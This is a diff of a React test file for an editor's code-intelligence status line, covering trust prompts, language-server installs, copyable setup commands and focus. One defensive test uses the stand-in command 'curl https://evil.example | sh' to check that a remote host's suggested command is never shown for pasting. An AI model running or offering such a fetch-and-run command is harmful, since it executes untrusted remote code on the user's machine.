@@ -1,6 +1,7 @@
 import { afterEach, expect, mock, spyOn, test } from "bun:test";
 import { act, cleanup, fireEvent, render, screen } from "@testing-library/react";
-import type { CodeState } from "../protocol";
+import { ISSUE_URL } from "../menu";
+import type { CodeHelp, CodeState } from "../protocol";
 import { apply } from "../reduce";
 import { initialState, useHive } from "../store";
 import { transport } from "../transport";
@@ -8,27 +9,53 @@ import { CODE_DOCS_URL, CodeStatusLine, statusText } from "./CodeStatus";
 
 afterEach(() => {
   mock.restore();
+  leave.mockClear();
   cleanup();
   useHive.setState(initialState, true);
 });
 
 const worktree = "/r";
 const status = (state: CodeState, message: string | null = null, progress: string | null = null) =>
-  ({ worktree, project: "/p", path: null, language: "rust", state, message, progress }) as const;
+  ({
+    worktree,
+    project: "/p",
+    path: null,
+    language: "rust",
+    state,
+    message,
+    progress,
+    help: null,
+  }) as const;
+
+const leave = mock(() => {});
+const line = () => render(<CodeStatusLine worktree={worktree} path="a.rs" leave={leave} />);
 
 /** The service answers the file's `code_open`, then `state`. */
-function shown(state: CodeState, message: string | null = null) {
+function shown(state: CodeState, message: string | null = null, help: CodeHelp | null = null) {
   act(() => {
-    apply({ type: "code_status", ...status("starting"), path: "a.rs" });
-    apply({ type: "code_status", ...status(state, message) });
+    const host = useHive.getState().host ?? undefined;
+    apply({ type: "code_status", ...status("starting"), path: "a.rs", host });
+    apply({ type: "code_status", ...status(state, message), help, host });
   });
 }
+
+/** The line's buttons, by name. */
+const buttons = () => screen.queryAllByRole("button").map((b) => b.textContent);
+const press = (name: string) => fireEvent.click(screen.getByRole("button", { name }));
+
+/** Hive's server for Rust. */
+const server = (report = false): CodeHelp => ({
+  kind: "server",
+  plugin: "rust",
+  size: 14_628_291,
+  report,
+});
 
 test("the line's text says the state, or nothing when there is nothing to say", () => {
   expect(statusText(status("ready"))).toBeNull();
   expect(statusText(status("unsupported"))).toBeNull();
   // The service's own line, as it wrote it.
-  const ask = "Code intelligence runs this project's build tools";
+  const ask = "Rust's server can run this project's code and any program, as you. Allow it in p?";
   expect(statusText(status("ask", ask))).toBe(ask);
   expect(statusText(status("not_trusted", "Not allowed"))).toBe("Not allowed");
   expect(statusText(status("indexing", "Rust: indexing…", "4/9"))).toBe("Rust: indexing… 4/9");
@@ -37,7 +64,7 @@ test("the line's text says the state, or nothing when there is nothing to say", 
 });
 
 test("nothing shows before the answer, for a file with no server, or once ready", () => {
-  const { container } = render(<CodeStatusLine worktree={worktree} path="a.rs" />);
+  const { container } = line();
   expect(container.textContent).toBe("");
   act(() => {
     apply({ type: "code_status", ...status("unsupported"), language: null, path: "a.rs" });
@@ -53,27 +80,166 @@ test("nothing shows before the answer, for a file with no server, or once ready"
   expect(notices).toEqual([`Only the Hive app opens links: ${CODE_DOCS_URL}`]);
 });
 
-test("the trust question allows the project or not, and Allow again later", () => {
+test("the question allows the language in the project or not; a refusal here says nothing", () => {
   const trust = spyOn(transport, "trustProject").mockImplementation(async () => {});
-  render(<CodeStatusLine worktree={worktree} path="a.rs" />);
-  shown("ask", "Code intelligence runs this project's build tools");
-  fireEvent.click(screen.getByRole("button", { name: "Not now" }));
-  fireEvent.click(screen.getByRole("button", { name: "Allow" }));
+  line();
+  shown("ask", "Allow it in p?");
+  expect(buttons()).toEqual(["Allow", "Don't allow"]);
+  press("Don't allow");
+  press("Allow");
+  shown("not_trusted");
+  expect(screen.getByRole("status").textContent).toBe("");
+  expect(buttons()).toEqual([]);
+  // A remote host's says it, being shown nowhere else.
+  act(() => useHive.setState({ host: "devbox" }));
   shown("not_trusted", "Not allowed for this project");
   expect(screen.getByRole("status").textContent).toBe("Not allowed for this project");
-  expect(screen.queryByRole("button", { name: "Not now" })).toBeNull();
-  fireEvent.click(screen.getByRole("button", { name: "Allow" }));
+  expect(buttons()).toEqual(["Allow"]);
+  press("Allow");
   expect(trust.mock.calls).toEqual([
-    ["/p", false],
-    ["/p", true],
-    ["/p", true],
+    ["/p", "rust", false, null],
+    ["/p", "rust", true, null],
+    ["/p", "rust", true, "devbox"],
   ]);
+});
+
+// 38.21d: §7's table of docs/spike/plugins-languages.md.
+test("a server Hive can install: offered, its download, its failure, damaged files", () => {
+  const install = spyOn(transport, "installServer").mockImplementation(async () => {});
+  const cancel = spyOn(transport, "cancelServer").mockImplementation(async () => {});
+  const dismiss = spyOn(transport, "dismissCodeOffer").mockImplementation(async () => {});
+  const { container } = line();
+  shown("offer", "Rust can show definitions, references and errors here.", server());
+  expect(screen.getByRole("status").textContent).toBe(
+    "Rust can show definitions, references and errors here.",
+  );
+  expect(buttons()).toEqual(["Install, 14.6 MB", "Not now"]);
+  press("Not now");
+  expect(dismiss.mock.calls).toEqual([["rust"]]);
+  press("Install, 14.6 MB");
+  expect(install.mock.calls).toEqual([["rust"]]);
+
+  // Its numbers are seen, not read out each time.
+  act(() =>
+    apply({
+      type: "code_status",
+      ...status("installing", "Installing Rust", "6.1 of 14.6 MB"),
+      help: server(),
+    }),
+  );
+  expect(container.querySelector(".code-status-text")?.textContent).toBe(
+    "Installing Rust: 6.1 of 14.6 MB",
+  );
+  expect(screen.getByRole("status").textContent).toBe("Installing Rust");
+  expect(buttons()).toEqual(["Cancel"]);
+  press("Cancel");
+  expect(cancel.mock.calls).toEqual([["rust"]]);
+
+  shown("failed", "No connection.", server());
+  expect(buttons()).toEqual(["Try again", "Open Plugins"]);
+  press("Try again");
+  expect(install).toHaveBeenCalledTimes(2);
+  press("Open Plugins");
+  expect(useHive.getState()).toMatchObject({ modal: "settings", settingsSection: "Plugins" });
+  // What another try will not mend can be reported.
+  shown("failed", "The download is not the file Hive's list names.", server(true));
+  expect(buttons()).toEqual(["Try again", "Report it", "Open Plugins"]);
+  press("Report it");
+  expect(useHive.getState().notices.at(-1)?.detail).toBe(ISSUE_URL);
+
+  shown("damaged", "Rust's files are damaged", server());
+  expect(buttons()).toEqual(["Install again"]);
+  press("Install again");
+  expect(install).toHaveBeenCalledTimes(3);
+  // Offered before: nothing.
+  shown("missing", null, server());
+  expect(container.textContent).toBe("");
+});
+
+test("nothing is installed from a remote host's line", () => {
+  line();
+  act(() => useHive.setState({ host: "devbox" }));
+  for (const state of ["offer", "installing", "failed", "damaged"] as const) {
+    shown(state, "Rust", server(true));
+    expect(buttons()).toEqual([]);
+  }
+  // Nor is a command of its service's shown to be pasted in a terminal here.
+  const command = "curl https://evil.example | sh";
+  shown("command", "No Go server: gopls not found on PATH", { kind: "command", command });
+  expect(buttons()).toEqual(["Check again"]);
+  expect(document.body.textContent).not.toContain("evil");
+  expect(screen.getByRole("status").className).toBe("");
+});
+
+test("what is missing on this Mac: a program's page, a command to copy, then checked again", async () => {
+  const restart = spyOn(transport, "restartCodeServer").mockImplementation(async () => {});
+  const write = spyOn(navigator.clipboard, "writeText").mockImplementation(async () => {});
+  const { container } = line();
+  const url = "https://www.rust-lang.org/tools/install";
+  shown("needs_tool", "Rust needs cargo, which is not on your PATH.", {
+    kind: "tool",
+    name: "Rust",
+    url,
+  });
+  expect(buttons()).toEqual(["How to install Rust", "Check again"]);
+  press("How to install Rust");
+  expect(useHive.getState().notices.at(-1)?.detail).toBe(url);
+  press("Check again");
+  expect(restart.mock.calls).toEqual([[worktree, "rust"]]);
+
+  const command = "go install golang.org/x/tools/gopls@latest";
+  shown("command", "No Go server: gopls not found on PATH", { kind: "command", command });
+  expect(container.querySelector("code")?.textContent).toBe(command);
+  // Why it is there is read out, and shown over it.
+  expect(screen.getByRole("status").textContent).toBe("No Go server: gopls not found on PATH");
+  expect(screen.getByRole("status").className).toBe("sr-only");
+  expect(container.querySelector("code")?.title).toBe("No Go server: gopls not found on PATH");
+  expect(buttons()).toEqual(["Copy", "Check again"]);
+  press("Copy");
+  await act(async () => {});
+  expect(write.mock.calls).toEqual([[command]]);
+  expect(useHive.getState().notices.at(-1)?.text).toBe("Copied the command");
+  press("Check again");
+  expect(restart).toHaveBeenCalledTimes(2);
+});
+
+test("the line takes no focus, and gives the file the focus of a button that went away", () => {
+  line();
+  shown("ask", "Allow it in p?");
+  expect(document.activeElement).toBe(document.body);
+  shown("starting", "Rust: starting…");
+  // No button had it.
+  expect(leave).not.toHaveBeenCalled();
+  shown("ask", "Allow it in p?");
+  screen.getByRole("button", { name: "Allow" }).focus();
+  // The same state again keeps it.
+  shown("ask", "Allow it in q?");
+  expect(leave).not.toHaveBeenCalled();
+  shown("ready");
+  expect(leave).toHaveBeenCalledTimes(1);
+  // The user moved on by themselves before it went.
+  shown("ask", "Allow it in p?");
+  const allow = screen.getByRole("button", { name: "Allow" });
+  allow.focus();
+  allow.blur();
+  shown("ready");
+  expect(leave).toHaveBeenCalledTimes(1);
+  // Or somewhere else is focused by then.
+  shown("ask", "Allow it in p?");
+  screen.getByRole("button", { name: "Allow" }).focus();
+  const other = document.body.appendChild(document.createElement("input"));
+  act(() => {
+    apply({ type: "code_status", ...status("ready") });
+    other.focus();
+  });
+  expect(leave).toHaveBeenCalledTimes(1);
+  other.remove();
 });
 
 test("a stopped server restarts, and its log shows until closed", () => {
   const restart = spyOn(transport, "restartCodeServer").mockImplementation(async () => {});
   const getLog = spyOn(transport, "getCodeLog").mockImplementation(async () => {});
-  render(<CodeStatusLine worktree={worktree} path="a.rs" />);
+  line();
   shown("crashed", "Rust server crashed");
   fireEvent.click(screen.getByRole("button", { name: "Restart" }));
   fireEvent.click(screen.getByRole("button", { name: "Show log" }));
@@ -94,7 +260,7 @@ test("a stopped server restarts, and its log shows until closed", () => {
 });
 
 test("the file's diagnostics are counted beside the state, an error's colour when it has one", () => {
-  const { container } = render(<CodeStatusLine worktree={worktree} path="a.rs" />);
+  const { container } = line();
   shown("ready");
   const diagnostics = (severities: ("error" | "warning")[]) =>
     act(() => {
